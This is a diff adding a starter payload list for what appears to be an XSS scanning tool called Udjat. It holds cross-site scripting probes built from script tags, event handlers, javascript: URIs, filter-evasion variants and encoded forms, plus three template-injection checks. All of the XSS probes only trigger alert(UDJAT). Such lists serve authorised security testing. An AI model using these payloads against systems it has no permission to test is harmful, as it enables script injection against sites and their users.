@@ -1,0 +1,36 @@
+# Udjat STARTER set — curated detection canaries (single-payload reflection checks).
+# Replace/extend on Kali with SecLists, e.g.:
+#   cp /usr/share/seclists/Fuzzing/XSS/*.txt xss.txt  (after: apt install seclists)
+<script>alert(UDJAT)</script>
+"><script>alert(UDJAT)</script>
+'><script>alert(UDJAT)</script>
+<svg onload=alert(UDJAT)>
+"><svg onload=alert(UDJAT)>
+<img src=x onerror=alert(UDJAT)>
+"><img src=x onerror=alert(UDJAT)>
+<body onload=alert(UDJAT)>
+<input onfocus=alert(UDJAT) autofocus>
+<details open ontoggle=alert(UDJAT)>
+<marquee onstart=alert(UDJAT)>
+'-alert(UDJAT)-'
+"-alert(UDJAT)-"
+';alert(UDJAT);//
+";alert(UDJAT);//
+</script><script>alert(UDJAT)</script>
+<ScRiPt>alert(UDJAT)</ScRiPt>
+<scr<script>ipt>alert(UDJAT)</scr<script>ipt>
+{{7*7}}
+${7*7}
+#{7*7}
+javascript:alert(UDJAT)
+JaVaScRiPt:alert(UDJAT)
+data:text/html,<script>alert(UDJAT)</script>
+<iframe src=javascript:alert(UDJAT)>
+<math><mi//xlink:href="data:x,<script>alert(UDJAT)</script>">
+'"--></script></style></title></textarea>alert(UDJAT)//
+<video><source onerror=alert(UDJAT)>
+<audio src=x onerror=alert(UDJAT)>
+<form><button formaction=javascript:alert(UDJAT)>x</button></form>
+<%2fscript><script>alert(UDJAT)</script>
+%3Cscript%3Ealert(UDJAT)%3C/script%3E
+&lt;script&gt;alert(UDJAT)&lt;/script&gt;
